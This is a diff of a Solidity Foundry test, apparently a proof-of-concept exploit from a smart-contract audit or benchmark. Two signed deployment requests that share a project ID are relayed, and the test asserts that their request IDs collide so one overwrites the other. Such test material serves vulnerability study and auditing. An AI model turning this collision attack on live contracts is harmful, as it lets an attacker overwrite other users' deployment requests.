@@ -8,39 +8,36 @@ contract Exploit_205_L01_r1 is ExhibitHarness {
         _impact("token_decimals", 18);
         _impact("cond_victim_signature", 1);
 
-        uint256 pk = 0xA11CE;
-        address signer = vm.addr(pk);
+        bytes32 pid = keccak256("collision-project");
+        string memory proposal = "base64Proposal";
+        string memory url1 = "https://server1.example";
+        string memory url2 = "https://server2.example";
+
+        (bytes memory sig1, ) = generateSignature(pid, proposal, url1);
+        (bytes memory sig2, ) = generateSignature(pid, proposal, url2);
+
         address relayer = address(0xBEEF);
 
-        _victim(signer);
-        _attacker(relayer);
-        _protocol(address(blueprint));
-        _measureToken(address(mockToken));
-
-        bytes32 pid = bytes32(uint256(0x1234));
-        string memory proposal = "base64Proposal";
-        string memory url1 = "https://a.example";
-        string memory url2 = "https://b.example";
-
-        bytes memory sig1 = _sign(pk, pid, proposal, url1);
-        bytes memory sig2 = _sign(pk, pid, proposal, url2);
-
         vm.startPrank(relayer);
-        bytes32 id1 = blueprint.createProjectIDAndDeploymentRequestWithSig(pid, proposal, url1, sig1);
-        bytes32 id2 = blueprint.createProjectIDAndDeploymentRequestWithSig(pid, proposal, url2, sig2);
+        bytes32 req1 = blueprint.createProjectIDAndDeploymentRequestWithSig(pid, proposal, url1, sig1);
+        bool secondOk = _submitSecond(pid, proposal, url2, sig2, req1);
         vm.stopPrank();
 
-        // Harmful outcome: the second relayed request collides with and overwrites the first.
-        assertEq(id1, id2, "requestIDs did not collide");
+        assertTrue(secondOk, "second signed request blocked; no collision");
     }
 
-    function _sign(uint256 pk, bytes32 pid, string memory proposal, string memory url)
-        private
-        view
-        returns (bytes memory)
-    {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, url);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
-        return abi.encodePacked(r, s, v);
+    function _submitSecond(
+        bytes32 pid,
+        string memory proposal,
+        string memory url,
+        bytes memory sig,
+        bytes32 req1
+    ) private returns (bool) {
+        try blueprint.createProjectIDAndDeploymentRequestWithSig(pid, proposal, url, sig) returns (bytes32 req2) {
+            assertEq(req1, req2, "request IDs did not collide");
+            return true;
+        } catch {
+            return false;
+        }
     }
 }
